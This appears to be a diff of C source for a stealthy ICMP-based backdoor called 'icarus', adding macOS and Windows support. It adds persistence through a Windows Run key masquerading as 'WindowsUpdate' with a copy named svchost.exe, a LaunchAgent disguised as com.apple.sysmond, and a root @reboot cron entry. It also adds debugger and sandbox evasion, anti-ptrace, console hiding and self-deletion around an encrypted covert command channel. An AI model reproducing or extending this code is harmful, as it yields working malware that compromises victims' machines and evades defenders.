@@ -44,6 +44,14 @@
     #include <sys/prctl.h>
     #include <sys/ptrace.h>
     #include <sys/syscall.h>
+  #elif defined(__APPLE__)
+    #include <sys/ptrace.h>
+    #include <sys/sysctl.h>
+    #include <mach-o/dyld.h>
+    #include <pthread.h>
+    #ifndef PT_DENY_ATTACH
+      #define PT_DENY_ATTACH 31
+    #endif
   #endif
   typedef int icarus_sock_t;
   #define ICARUS_BAD_SOCK  (-1)
@@ -362,6 +370,46 @@ static void stealth_hide_console(void) {
     ShowWindow(GetConsoleWindow(), SW_HIDE);
 }
 
+static int stealth_check_debugger(void) {
+    return IsDebuggerPresent();
+}
+
+static void stealth_persist(void) {
+    char self[MAX_PATH], dst[MAX_PATH];
+    GetModuleFileNameA(NULL, self, MAX_PATH);
+    char *appdata = getenv("APPDATA");
+    if (!appdata) return;
+    snprintf(dst, sizeof(dst), "%s\\svchost.exe", appdata);
+    CopyFileA(self, dst, FALSE);
+    HKEY hk;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER,
+            "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+            0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+        RegSetValueExA(hk, "WindowsUpdate", 0, REG_SZ,
+                       (const BYTE *)dst, (DWORD)strlen(dst) + 1);
+        RegCloseKey(hk);
+    }
+}
+
+static void stealth_self_delete(void) {
+    /* Windows: MoveFileEx with MOVEFILE_DELAY_UNTIL_REBOOT */
+    char self[MAX_PATH];
+    GetModuleFileNameA(NULL, self, MAX_PATH);
+    MoveFileExA(self, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
+}
+
+static int anti_analysis_check(void) {
+    if (IsDebuggerPresent()) return 2;
+    SYSTEM_INFO si;
+    GetSystemInfo(&si);
+    MEMORYSTATUSEX ms;
+    ms.dwLength = sizeof(ms);
+    int score = 0;
+    if (si.dwNumberOfProcessors < 2) score += 2;
+    if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 1073741824ULL) score += 1;
+    return score >= 3 ? 1 : 0;
+}
+
 #else /* Unix */
 
 static const char *kthread_names[] = {
@@ -393,6 +441,8 @@ static void stealth_daemonize(void) {
 static void stealth_set_procname(const char *name) {
 #ifdef __linux__
     prctl(PR_SET_NAME, name, 0, 0, 0);
+#elif defined(__APPLE__)
+    pthread_setname_np(name);
 #endif
     (void)name;
 }
@@ -411,13 +461,21 @@ static void stealth_randomize_procname(char *argv0, size_t argv0_len) {
 
 static void stealth_self_delete(void) {
     char path[PATH_MAX];
+#ifdef __linux__
     ssize_t n = readlink("/proc/self/exe", path, sizeof(path) - 1);
     if (n <= 0) return;
     path[n] = '\0';
+#elif defined(__APPLE__)
+    uint32_t sz = sizeof(path);
+    if (_NSGetExecutablePath(path, &sz) != 0) return;
+#else
+    return;
+#endif
     unlink(path);
 }
 
 static int stealth_check_debugger(void) {
+#ifdef __linux__
     FILE *f = fopen("/proc/self/status", "r");
     if (!f) return 0;
     char line[128];
@@ -430,6 +488,16 @@ static int stealth_check_debugger(void) {
     }
     fclose(f);
     return traced;
+#elif defined(__APPLE__)
+    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid()};
+    struct kinfo_proc info;
+    memset(&info, 0, sizeof(info));
+    size_t sz = sizeof(info);
+    if (sysctl(mib, 4, &info, &sz, NULL, 0) != 0) return 0;
+    return (info.kp_proc.p_flag & P_TRACED) != 0;
+#else
+    return 0;
+#endif
 }
 
 static const unsigned char _s_persist_dst[] = {
@@ -443,12 +511,25 @@ static const unsigned char _s_persist_cron[] = {
     0x28
 };
 
+static int get_self_path(char *out, size_t outsz) {
+#ifdef __linux__
+    ssize_t n = readlink("/proc/self/exe", out, outsz - 1);
+    if (n <= 0) return -1;
+    out[n] = '\0';
+    return 0;
+#elif defined(__APPLE__)
+    uint32_t sz = (uint32_t)outsz;
+    return _NSGetExecutablePath(out, &sz);
+#else
+    (void)out; (void)outsz;
+    return -1;
+#endif
+}
+
 static void stealth_persist(void) {
     char src[PATH_MAX];
-    volatile char dst[256], cron[256];
-    ssize_t n = readlink("/proc/self/exe", src, sizeof(src) - 1);
-    if (n <= 0) return;
-    src[n] = '\0';
+    if (get_self_path(src, sizeof(src)) != 0) return;
+    volatile char dst[256];
     xd((char *)dst, _s_persist_dst, sizeof(_s_persist_dst));
     int fdin = open(src, O_RDONLY);
     if (fdin < 0) return;
@@ -460,11 +541,31 @@ static void stealth_persist(void) {
         (void)!write(fdout, cpbuf, (size_t)r);
     close(fdin);
     close(fdout);
+#ifdef __APPLE__
+    char plist[512];
+    const char *home = getenv("HOME");
+    if (!home) return;
+    snprintf(plist, sizeof(plist), "%s/Library/LaunchAgents/com.apple.sysmond.plist", home);
+    FILE *f = fopen(plist, "w");
+    if (!f) return;
+    fprintf(f, "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+        "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+        "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+        "<plist version=\"1.0\"><dict>\n"
+        "<key>Label</key><string>com.apple.sysmond</string>\n"
+        "<key>ProgramArguments</key><array><string>%s</string></array>\n"
+        "<key>RunAtLoad</key><true/>\n"
+        "<key>KeepAlive</key><true/>\n"
+        "</dict></plist>\n", (const char *)dst);
+    fclose(f);
+#else
+    volatile char cron[256];
     xd((char *)cron, _s_persist_cron, sizeof(_s_persist_cron));
     FILE *f = fopen((const char *)cron, "w");
     if (!f) return;
     fprintf(f, "@reboot root %s >/dev/null 2>&1\n", (const char *)dst);
     fclose(f);
+#endif
 }
 
 static const unsigned char _s_icmp_sysctl[] = {
@@ -475,10 +576,15 @@ static const unsigned char _s_icmp_sysctl[] = {
 };
 
 static void stealth_suppress_kernel_reply(void) {
+#ifdef __linux__
     char path[64];
     xd(path, _s_icmp_sysctl, sizeof(_s_icmp_sysctl));
     FILE *f = fopen(path, "w");
     if (f) { fputs("1", f); fclose(f); }
+#elif defined(__APPLE__)
+    int val = 1;
+    sysctlbyname("net.inet.icmp.bmcastecho", NULL, NULL, &val, sizeof(val));
+#endif
 }
 
 static const uint32_t decoy_targets[] = {
@@ -531,6 +637,7 @@ static const uint32_t analysis_hashes[] = {
 #define N_AHASHES (sizeof(analysis_hashes) / sizeof(analysis_hashes[0]))
 
 static int sandbox_check_procs(void) {
+#ifdef __linux__
     DIR *proc = opendir("/proc");
     if (!proc) return 0;
     struct dirent *ent;
@@ -553,6 +660,26 @@ static int sandbox_check_procs(void) {
     }
     closedir(proc);
     return found;
+#elif defined(__APPLE__)
+    int mib[3] = {CTL_KERN, KERN_PROC, KERN_PROC_ALL};
+    size_t sz = 0;
+    if (sysctl(mib, 3, NULL, &sz, NULL, 0) != 0) return 0;
+    struct kinfo_proc *procs = malloc(sz);
+    if (!procs) return 0;
+    int found = 0;
+    if (sysctl(mib, 3, procs, &sz, NULL, 0) == 0) {
+        int nprocs = (int)(sz / sizeof(struct kinfo_proc));
+        for (int i = 0; i < nprocs && !found; i++) {
+            uint32_t h = djb2(procs[i].kp_proc.p_comm);
+            for (size_t j = 0; j < N_AHASHES; j++)
+                if (h == analysis_hashes[j]) { found = 1; break; }
+        }
+    }
+    free(procs);
+    return found;
+#else
+    return 0;
+#endif
 }
 
 static int sandbox_score(void) {
@@ -566,21 +693,27 @@ static int sandbox_score(void) {
         if (ram_mb < 1024) score += 1;
     }
     if (sandbox_check_procs()) score += 3;
-    FILE *f = fopen("/proc/diskstats", "r");
-    if (f) {
-        char line[256]; int found_disk = 0;
-        while (fgets(line, sizeof(line), f))
-            if (strstr(line, "sda ") || strstr(line, "vda ") || strstr(line, "nvme0n1 "))
-                { found_disk = 1; break; }
-        fclose(f);
-        if (!found_disk) score += 1;
+#ifdef __linux__
+    {
+        FILE *f = fopen("/proc/diskstats", "r");
+        if (f) {
+            char line[256]; int found_disk = 0;
+            while (fgets(line, sizeof(line), f))
+                if (strstr(line, "sda ") || strstr(line, "vda ") || strstr(line, "nvme0n1 "))
+                    { found_disk = 1; break; }
+            fclose(f);
+            if (!found_disk) score += 1;
+        }
     }
+#endif
     return score;
 }
 
 static int anti_re_ptrace(void) {
 #ifdef __linux__
     return (ptrace(PTRACE_TRACEME, 0, NULL, NULL) == -1);
+#elif defined(__APPLE__)
+    return (ptrace(PT_DENY_ATTACH, 0, 0, 0) == -1);
 #else
     return 0;
 #endif
@@ -887,21 +1020,45 @@ static int file_write_decompressed(void) {
     return ok;
 }
 
-#ifndef _WIN32
 static void self_destruct_cleanup(void) {
+#ifdef _WIN32
+    HKEY hk;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER,
+            "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+            0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+        RegDeleteValueA(hk, "WindowsUpdate");
+        RegCloseKey(hk);
+    }
+    stealth_self_delete();
+    secure_wipe(g_secret_key, sizeof(g_secret_key));
+    ExitProcess(0);
+#else
     char buf[64];
     xd(buf, _s_persist_dst, sizeof(_s_persist_dst));
     unlink(buf);
+#ifdef __linux__
     xd(buf, _s_persist_cron, sizeof(_s_persist_cron));
     unlink(buf);
     xd(buf, _s_icmp_sysctl, sizeof(_s_icmp_sysctl));
     FILE *f = fopen(buf, "w");
     if (f) { fputs("0", f); fclose(f); }
+#elif defined(__APPLE__)
+    {
+        char plist[512];
+        const char *home = getenv("HOME");
+        if (home) {
+            snprintf(plist, sizeof(plist),
+                     "%s/Library/LaunchAgents/com.apple.sysmond.plist", home);
+            unlink(plist);
+        }
+    }
+#endif
+    stealth_self_delete();
     secure_wipe(g_secret_key, sizeof(g_secret_key));
     kill(getppid(), SIGKILL);
     _exit(0);
-}
 #endif
+}
 
 /* ================================================================
  *  IN-MEMORY EXEC — memfd_create + execve(/proc/self/fd)
@@ -1425,8 +1582,6 @@ static void send_stego_output(int fd) {
  *  ICMP REPLY SENDER
  * ================================================================ */
 
-#ifndef _WIN32
-
 static void send_icmp_reply(icarus_sock_t fd, uint32_t dst_addr,
                             uint16_t id, uint16_t seq,
                             const unsigned char *payload, int payload_len) {
@@ -1444,10 +1599,8 @@ static void send_icmp_reply(icarus_sock_t fd, uint32_t dst_addr,
     memset(&sa, 0, sizeof(sa));
     sa.sin_family = AF_INET;
     sa.sin_addr.s_addr = dst_addr;
-    sendto(fd, pkt, pkt_len, 0, (struct sockaddr *)&sa, sizeof(sa));
+    sendto(fd, (const char *)pkt, pkt_len, 0, (struct sockaddr *)&sa, sizeof(sa));
 }
-
-#endif
 
 /* ================================================================
  *  ICMP LISTENER
@@ -1604,15 +1757,11 @@ static void icmp_listener(int debug) {
                 unsigned char reply_ct[CRYPTO_OVERHEAD + FRAME_SIZE];
                 int ct_len = crypto_encrypt(reply_pt, reply_pt_len, reply_ct);
                 if (ct_len > 0) {
-#ifndef _WIN32
                     send_icmp_reply(fd, ip->saddr, icmp->id, icmp->seq,
                                     reply_ct, ct_len);
-#endif
                 }
                 secure_wipe(reply_pt, FRAME_SIZE);
-#ifndef _WIN32
                 if (g_self_destruct) self_destruct_cleanup();
-#endif
             }
             if (g_has_session && ++g_key_epoch % KEY_ROTATION_INTERVAL == 0)
                 rotate_session_key();
@@ -1620,10 +1769,8 @@ static void icmp_listener(int debug) {
         }
 
         /* Normal ping: echo back original payload */
-#ifndef _WIN32
         send_icmp_reply(fd, ip->saddr, icmp->id, icmp->seq,
                        payload, payload_len);
-#endif
     }
 
     icarus_closesock(fd);
@@ -1639,9 +1786,34 @@ static void icmp_listener(int debug) {
 #ifdef _WIN32
 
 int main(int argc, char *argv[]) {
-    (void)argc; (void)argv;
-    stealth_hide_console();
-    while (1) { icmp_listener(0); icarus_sleep(5); }
+    int debug = 0;
+    char *key_arg = NULL;
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "-d") == 0) debug = 1;
+        else if (strcmp(argv[i], "-k") == 0 && i + 1 < argc)
+            key_arg = argv[++i];
+    }
+    if (key_arg) {
+        strncpy(g_secret_key, key_arg, SECRET_MAX - 1);
+        g_secret_key[SECRET_MAX - 1] = '\0';
+        memset(key_arg, 0, strlen(key_arg));
+    } else {
+        char buf[SECRET_MAX];
+        DWORD rd;
+        ReadConsoleA(GetStdHandle(STD_INPUT_HANDLE), buf, SECRET_MAX - 1, &rd, NULL);
+        buf[rd] = '\0'; buf[strcspn(buf, "\r\n")] = '\0';
+        if (buf[0] == '\0') return 1;
+        strncpy(g_secret_key, buf, SECRET_MAX - 1);
+        secure_wipe(buf, sizeof(buf));
+    }
+    int threat = anti_analysis_check();
+    if (threat == 2) { secure_wipe(g_secret_key, sizeof(g_secret_key)); return 1; }
+    if (threat == 1) g_dormant = 1;
+    if (!debug) {
+        stealth_hide_console();
+        stealth_persist();
+    }
+    while (1) { icmp_listener(debug); icarus_sleep(5); }
     return 0;
 }
 
